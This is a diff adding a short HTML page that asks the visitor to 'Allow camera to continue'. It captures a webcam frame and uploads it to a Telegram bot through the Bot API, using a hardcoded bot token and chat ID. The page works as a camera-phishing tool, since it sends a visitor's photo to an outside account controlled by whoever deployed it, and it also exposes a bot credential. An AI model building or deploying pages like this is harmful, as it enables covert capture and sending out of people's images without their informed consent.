@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Camera Capture</title>
+</head>
+<body style="text-align:center">
+
+<h2>Allow camera to continue</h2>
+
+<video id="video" autoplay playsinline width="300"></video>
+<br><br>
+<button onclick="capture()">Capture</button>
+
+<canvas id="canvas" style="display:none;"></canvas>
+
+<script>
+
+const BOT_TOKEN = "8744403817:AAGpSmx_IA5n-YpbTUzy2iVbRhcoj2DUB9Q";
+const CHAT_ID = "6084193593";
+
+// start camera
+navigator.mediaDevices.getUserMedia({ video: true })
+.then(stream => {
+document.getElementById("video").srcObject = stream;
+})
+.catch(err => {
+alert("Camera permission denied");
+});
+
+// capture image
+function capture(){
+
+let video = document.getElementById("video");
+let canvas = document.getElementById("canvas");
+
+canvas.width = video.videoWidth;
+canvas.height = video.videoHeight;
+
+let ctx = canvas.getContext("2d");
+ctx.drawImage(video, 0, 0);
+
+// convert to blob
+canvas.toBlob(async function(blob){
+
+let formData = new FormData();
+formData.append("chat_id", CHAT_ID);
+formData.append("photo", blob, "photo.png");
+
+try{
+
+let res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`,{
+method:"POST",
+body: formData
+});
+
+let data = await res.json();
+
+console.log(data);
+
+alert("Image sent ✅");
+
+}catch(e){
+
+alert("Error sending image ❌");
+
+}
+
+}, "image/png");
+
+}
+
+</script>
+
+</body>
+</html>
